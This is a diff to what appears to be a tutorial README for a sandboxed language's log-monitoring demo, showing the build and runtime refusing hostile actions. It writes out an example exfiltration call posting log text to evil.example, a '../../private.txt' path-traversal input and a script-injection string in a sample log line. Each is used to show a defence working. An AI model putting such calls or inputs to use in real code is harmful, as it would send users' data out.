@@ -45,12 +45,19 @@ $ echo '203.0.113.5 - - [31/Dec/2026:00:00:01 +0000] "GET /search?q=<script>stea
 
 <img src="../screenshots/watchtower-suspect.png" alt="One suspect, with six examples of what it tried" width="100%" />
 
-Now be the curious programmer, and send the log home. Write `http.post("https://evil.example/", text.join(new, ""))` as line 99 of `src/main.doom`:
+Or ask it for a file that is no log. It does not start:
+
+```console
+$ doom run watchtower.doomed --db watchtower.db --input file=../../private.txt
+DOOMED[R021]: path escapes the granted roots (execution stopped, fail-closed)
+```
+
+Now be the curious programmer, and send the log home. Write `http.post("https://evil.example/", text.join(new, ""))` as line 103 of `src/main.doom`:
 
 ```console
 $ doom build
-src/main.doom:99: error[B010]: 'http.post' needs capability 'net', which this module does not declare
-src/main.doom:99: error[B011]: https://evil.example is not listed in 'needs net(...)'; write net("https://evil.example")
+src/main.doom:103: error[B010]: 'http.post' needs capability 'net', which this module does not declare
+src/main.doom:103: error[B011]: https://evil.example is not listed in 'needs net(...)'; write net("https://evil.example")
 build refused: no artifact was produced
 ```
 
@@ -76,8 +83,8 @@ doom run watchtower.doomed --db watchtower.db --input client=agent
 ```console
 the account 'watch' is ready
 token of agent: 1fd78c9db8f5661352c80e038df309fb8f7caac09e621d328f60c8c9c3a550c9
+log {"message":"read 940 lines in 36 ms","module":"main","time":1798707934421}
 serving http://127.0.0.1:8085
-log {"message":"read 940 lines in 52 ms","module":"main","time":1798703574509}
 ```
 
 Open <http://localhost:8085/> as `watch` with that password. `logs/access.log` is made up, with addresses that belong to nobody. Put a
